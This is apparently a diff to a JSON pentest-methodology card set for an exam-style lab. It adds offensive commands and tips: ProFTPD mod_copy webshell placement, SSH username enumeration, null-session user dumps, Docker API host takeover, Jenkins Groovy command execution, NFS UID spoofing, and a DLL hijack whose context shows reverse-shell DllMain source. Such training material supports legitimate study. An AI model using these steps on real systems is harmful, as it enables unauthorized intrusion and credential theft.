@@ -1323,7 +1323,7 @@
    }
   ],
   "expected": "The ftp-anon script prints Anonymous FTP login allowed (FTP code 230) followed by a directory listing, or reports that anonymous login is not allowed. An interactive session shows the banner, then either 230 Login successful or 530 Login incorrect. wget mirrors the tree into a directory named after the host.",
-  "interpretation": "Anonymous access is the thing you are testing for, and the script answers it faster than the interactive client. If it is allowed, mirror everything before browsing: configuration files, backups and scripts in an FTP root are a common source of the credential that unlocks the real service. The version banner matters here more than on most services, because some FTP daemons have genuinely exploitable history - if the banner names an old product and version, look it up. Two traps cost people files. The client's default transfer mode can corrupt binaries and archives, so switch to binary before pulling anything that is not text. And a writable directory is only useful if you know where it lands on the filesystem: uploading into an anonymous FTP root that nothing serves achieves nothing, whereas the same upload into a directory that the web server also serves is a shell. Test writability deliberately rather than assuming, and note that write permission can exist in a subdirectory while the root refuses you.",
+  "interpretation": "Anonymous access is the thing you are testing for, and the script answers it faster than the interactive client. If it is allowed, mirror everything before browsing: configuration files, backups and scripts in an FTP root are a common source of the credential that unlocks the real service. The version banner matters here more than on most services, because some FTP daemons have genuinely exploitable history - if the banner names an old product and version, look it up. Two traps cost people files. The client's default transfer mode can corrupt binaries and archives, so switch to binary before pulling anything that is not text. And a writable directory is only useful if you know where it lands on the filesystem: uploading into an anonymous FTP root that nothing serves achieves nothing, whereas the same upload into a directory that the web server also serves is a shell. Test writability deliberately rather than assuming, and note that write permission can exist in a subdirectory while the root refuses you.\n\nTwo version-specific routes worth a searchsploit before anything slower: the vsftpd 2.3.4 backdoor, and ProFTPD mod_copy, where SITE CPFR and SITE CPTO copy a file anywhere the daemon can write with no credential at all - which is a webshell into the webroot if the two overlap.",
   "decision": [
    {
     "set": "done_find",
@@ -1425,7 +1425,7 @@
    }
   ],
   "expected": "An ssh-auth-methods block listing the methods offered, typically publickey and password, or publickey alone, plus the version string, for example OpenSSH 8.4p1 Debian 5+deb11u1, and a long list of key-exchange and cipher algorithms.",
-  "interpretation": "The deciding fact is whether password authentication is offered. If the server lists publickey only, there is nothing to spray and no amount of hydra will change that - park SSH and go find a key or a credential elsewhere, because on these boxes SSH is nearly always the destination you arrive at with something you found on the web service or in a share, not the front door. The OpenSSH version is worth recording and worth a searchsploit look, but treat the results sceptically: most hits against modern OpenSSH are username-enumeration or denial-of-service issues that give you no shell, and the distribution suffix in the banner often means a backported fix. Old key exchange and cipher algorithms are a real signal that the host is old overall, which matters more for your privesc expectations than for SSH itself. If you do find a private key, remember it must not be group or world readable or the client will refuse it outright, and a passphrase-protected key is a cracking job, not a dead end.",
+  "interpretation": "The deciding fact is whether password authentication is offered. If the server lists publickey only, there is nothing to spray and no amount of hydra will change that - park SSH and go find a key or a credential elsewhere, because on these boxes SSH is nearly always the destination you arrive at with something you found on the web service or in a share, not the front door. The OpenSSH version is worth recording and worth a searchsploit look, but treat the results sceptically: most hits against modern OpenSSH are username-enumeration or denial-of-service issues that give you no shell, and the distribution suffix in the banner often means a backported fix. Old key exchange and cipher algorithms are a real signal that the host is old overall, which matters more for your privesc expectations than for SSH itself. If you do find a private key, remember it must not be group or world readable or the client will refuse it outright, and a passphrase-protected key is a cracking job, not a dead end.\n\nOpenSSH before 7.7 leaks valid usernames through CVE-2018-15473: a malformed public-key auth request takes measurably longer for a real account. Treat it as a username oracle to feed a spray, not as a way in on its own.",
   "decision": [
    {
     "set": "done_find",
@@ -1660,6 +1660,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "dnsrecon -d '<DOMAIN>' -n $IP -t axfr",
+    "explanation": "Zone transfer through dnsrecon: it tries every nameserver it finds rather than the one you guessed"
+   },
+   {
     "cmd": "host '<DOMAIN>'; host www.'<DOMAIN>'; nslookup -type=TXT info.'<DOMAIN>' $IP",
     "explanation": "Forward lookups and a TXT record straight off the server. TXT is where SPF, verification strings and the occasional credential sit"
    },
@@ -1836,6 +1840,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "for u in $(cat /usr/share/seclists/Usernames/Names/names.txt); do finger $u@$IP 2>/dev/null | grep -v 'no such user'; done",
+    "explanation": "User enumeration by loop - finger-user-enum is not packaged on this box, and the finger client that is does the same job"
+   },
    {
     "cmd": "rsh $IP -l root id",
     "explanation": "Non-interactive form — runs one command, which is the quickest confirmation that the trust exists"
@@ -2448,6 +2456,14 @@
   ],
   "alternatives": [
    {
+    "cmd": "rpcclient -U '' -N $IP -c 'getdompwinfo;querydispinfo'",
+    "explanation": "Password policy and every user with their description in one call - the description field is a classic place to find a password"
+   },
+   {
+    "cmd": "rpcclient -U '' -N $IP -c 'queryuser 0x1f4'",
+    "explanation": "RID 500 by its hex RID: the real Administrator account name, which is frequently renamed"
+   },
+   {
     "cmd": "rpcclient -U '' -N $IP",
     "explanation": "Interactive null session - useful for trying enumdomgroups, querydispinfo and lsaquery once a null bind works"
    },
@@ -2540,7 +2556,7 @@
    }
   ],
   "expected": "A share table with Sharename, Type and Comment columns, or smbmap's version with a Permissions column reading NO ACCESS, READ ONLY or READ, WRITE. enum4linux-ng prints sectioned output for OS information, users, groups, shares and password policy. The vuln scripts print a block per script with a VULNERABLE or NOT VULNERABLE state, or nothing.",
-  "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.\n\nsmb-os-discovery needs SMBv1, which modern Windows does not enable, so an empty result from that script is a statement about the protocol rather than about the host - use the other scripts or nxc instead.",
+  "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.\n\nsmb-os-discovery needs SMBv1, which modern Windows does not enable, so an empty result from that script is a statement about the protocol rather than about the host - use the other scripts or nxc instead.\n\nIf ms17-010 does report vulnerable, use a manual exploit rather than the Metasploit module: the module locks your one allowed machine, and AutoBlue or send_and_execute does the same job without spending it.",
   "decision": [
    {
     "set": "done_find",
@@ -2561,6 +2577,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "nmap -p445 --script smb-protocols,smb-security-mode $IP",
+    "explanation": "Which dialects and whether signing is required - signing off is what makes a relay possible later"
+   },
    {
     "cmd": "nmap -v -p 139,445 --script smb-os-discovery $IP -oG scans/smb.txt",
     "explanation": "OS, domain and NetBIOS name before authentication. Needs SMBv1, which modern Windows disables - an empty result is the protocol, not the host"
@@ -2705,6 +2725,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "snmp-check $IP -c '<COMMUNITY>'",
+    "explanation": "A formatted report - users, processes, software, network - instead of a raw OID walk"
+   },
+   {
+    "cmd": "snmpbulkwalk -v2c -c '<COMMUNITY>' $IP . > snmp.txt && grep -iE 'pass|user|login' snmp.txt",
+    "explanation": "Bulk walk the whole tree, then grep it offline. Far faster than snmpwalk on a large tree"
+   },
    {
     "cmd": "snmpwalk -c <COMMUNITY> -v1 $IP 1.3.6.1.2.1.6.13.1.3",
     "explanation": "The TCP connection table: services listening on loopback that your port scan can never see"
@@ -3121,6 +3149,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "nmap -sU -p 623 --script ipmi-version $IP",
+    "explanation": "IPMI on a baseboard controller. The 2.0 hash disclosure needs a tool that is not installed here, so treat this as identification"
+   },
+   {
     "cmd": "nmap -Pn --script oracle-brute --script-args oracle-brute.sid=XE -p 1521 $IP",
     "explanation": "Credential attack once the SID is known — substitute the SID you recovered for XE"
    }
@@ -3182,7 +3214,7 @@
    }
   ],
   "expected": "showmount prints an Export list for the host, lines like /home 10.0.0.0/8 or /srv/share *. A successful mount is silent and the files simply appear under your mount point.",
-  "interpretation": "Read the right-hand column, not just the path. An export restricted to a specific host or network will refuse your mount even though showmount cheerfully lists it, so a listing is not access. An asterisk means anyone, and that is the finding. If showmount reports that the RPC program is not registered, NFS is not actually running behind that port and you should stop there. The export path must be typed exactly as showmount gives it - mounting a parent directory fails and looks like a permissions problem. The configuration worth hunting for is an export that does not remap root, because then a file you create as root locally is owned by root on the target, which is a straightforward route to privilege escalation once you have any foothold; the mirror image is an export that does remap root, where you need to match the owning numeric UID locally instead. Note that mounting leaves state on your own machine and on the server, and that a stale mount after a box revert will hang your shell until it is cleared.",
+  "interpretation": "Read the right-hand column, not just the path. An export restricted to a specific host or network will refuse your mount even though showmount cheerfully lists it, so a listing is not access. An asterisk means anyone, and that is the finding. If showmount reports that the RPC program is not registered, NFS is not actually running behind that port and you should stop there. The export path must be typed exactly as showmount gives it - mounting a parent directory fails and looks like a permissions problem. The configuration worth hunting for is an export that does not remap root, because then a file you create as root locally is owned by root on the target, which is a straightforward route to privilege escalation once you have any foothold; the mirror image is an export that does remap root, where you need to match the owning numeric UID locally instead. Note that mounting leaves state on your own machine and on the server, and that a stale mount after a box revert will hang your shell until it is cleared.\n\nWhen root squashing is on you are not always finished. Access is decided by numeric UID, so if the files you want belong to UID 1001, create a local user with that UID on your own machine and mount again - the export cannot tell the difference. And copy a binary from the TARGET for the SUID trick: your Kali bash may not run against its libc, which is why a static binary is the safer choice.",
   "decision": [
    {
     "set": "done_find",
@@ -3387,6 +3419,10 @@
   ],
   "priority": 21,
   "alternatives": [
+   {
+    "cmd": "mysql -h $IP -u root --skip-ssl -e 'SELECT 1;'",
+    "explanation": "Older servers reject the client default TLS. --skip-ssl is the fix for a handshake error that looks like a refused login"
+   },
    {
     "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' --ssl-mode=DISABLED -e 'SELECT 1;'",
     "explanation": "Older servers refuse the client default TLS; this is the fix for an unexplained handshake error"
@@ -3728,6 +3764,14 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "curl -s http://$IP:2375/containers/json",
+    "explanation": "An unauthenticated Docker API is root on the host: run a container mounting / and chroot into it"
+   },
+   {
+    "cmd": "echo 'stats items' | nc -nv $IP 11211",
+    "explanation": "Memcached key statistics, then memcdump to read the cached objects - session tokens live here"
+   },
    {
     "cmd": "curl -s \"http://$IP:9200/_search?pretty&size=100\"",
     "explanation": "Dumps the first hundred documents across every index for a quick look at what is stored"
@@ -4151,7 +4195,7 @@
    }
   ],
   "expected": "Correct manager credentials return the manager page's HTML, which is unmistakable - a table of deployed applications with start, stop and undeploy controls. Wrong credentials return a 401 with a short Tomcat error body, and a restricted manager returns a 403 with text about the remote address. A successful deploy answers with OK - Deployed application at context path.",
-  "interpretation": "The status code is the decision. A 401 means the manager exists and the credentials were wrong, so default pairs are worth a few tries. A 403 means the manager is restricted by source address, and no credential will help, so stop and look elsewhere. Anything that returns the manager HTML means you are in. Note that the human manager page and the scripted deploy endpoint are different paths with different behaviour, and a role that lets you log into one does not always let you use the other - a deploy that returns a 403 after a successful login is a role problem, not a password problem. Once a deploy succeeds, the application only runs when you request its context path, so have the listener running first; and remember you have left an artefact on the server, which belongs in your report and should be undeployed if you are asked to clean up. On exam rules, payload generation with msfvenom is not the same thing as using the framework's exploit modules - the single-machine restriction applies to the latter - but check the current exam guide rather than taking that from a card.",
+  "interpretation": "The status code is the decision. A 401 means the manager exists and the credentials were wrong, so default pairs are worth a few tries. A 403 means the manager is restricted by source address, and no credential will help, so stop and look elsewhere. Anything that returns the manager HTML means you are in. Note that the human manager page and the scripted deploy endpoint are different paths with different behaviour, and a role that lets you log into one does not always let you use the other - a deploy that returns a 403 after a successful login is a role problem, not a password problem. Once a deploy succeeds, the application only runs when you request its context path, so have the listener running first; and remember you have left an artefact on the server, which belongs in your report and should be undeployed if you are asked to clean up. On exam rules, payload generation with msfvenom is not the same thing as using the framework's exploit modules - the single-machine restriction applies to the latter - but check the current exam guide rather than taking that from a card.\n\nJenkins is the other console on these ports and is usually quicker than Tomcat: /script is a Groovy console that runs \"cmd /c whoami\".execute().text as the service account with no exploit at all. Check for open sign-up and default credentials first, and read credentials.xml once you are in - Jenkins stores credentials for other systems, which is normally what unlocks the next machine.",
   "decision": [
    {
     "set": "done_find",
@@ -15851,6 +15895,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "x86_64-w64-mingw32-gcc hijack.cpp --shared -o <MISSING>.dll",
+    "explanation": "Build the hijack DLL. The payload goes in DllMain under DLL_PROCESS_ATTACH, and it runs as whoever launches the application"
+   },
    {
     "cmd": "echo '#include <windows.h>\\nBOOL APIENTRY DllMain(HMODULE h,DWORD r,LPVOID l){if(r==DLL_PROCESS_ATTACH){system(\"C:\\\\Windows\\\\Temp\\\\rev.exe\");}return TRUE;}' > dll.c",
     "explanation": "Minimal DLL source that spawns your reverse shell on load (DLL_PROCESS_ATTACH)",
